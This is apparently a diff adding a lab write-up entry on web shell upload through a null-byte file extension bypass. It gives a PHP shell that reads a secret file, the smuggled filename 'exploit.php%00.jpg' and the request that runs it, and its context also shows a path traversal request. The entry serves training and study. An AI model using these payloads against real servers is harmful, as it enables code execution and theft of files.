@@ -286,6 +286,29 @@ GET /files/avatars/..%2fexploit.php
 
 ---
 
+### Web shell upload via obfuscated file extension
+
+**Methodology:** Only JPG/PNG are allowed, but a URL-encoded null byte truncates the filename — the validator sees `.jpg`, the filesystem saves `exploit.php`. Then request the PHP file to execute it.
+
+**Payload(s):**
+
+PHP shell (`exploit.php`):
+```
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+```
+
+Upload `filename` with null byte before `.jpg`:
+```
+filename="exploit.php%00.jpg"
+```
+
+Then fetch:
+```
+GET /files/avatars/exploit.php
+```
+
+---
+
 ## Authentication vulnerabilities
 
 ### Password reset poisoning via middleware
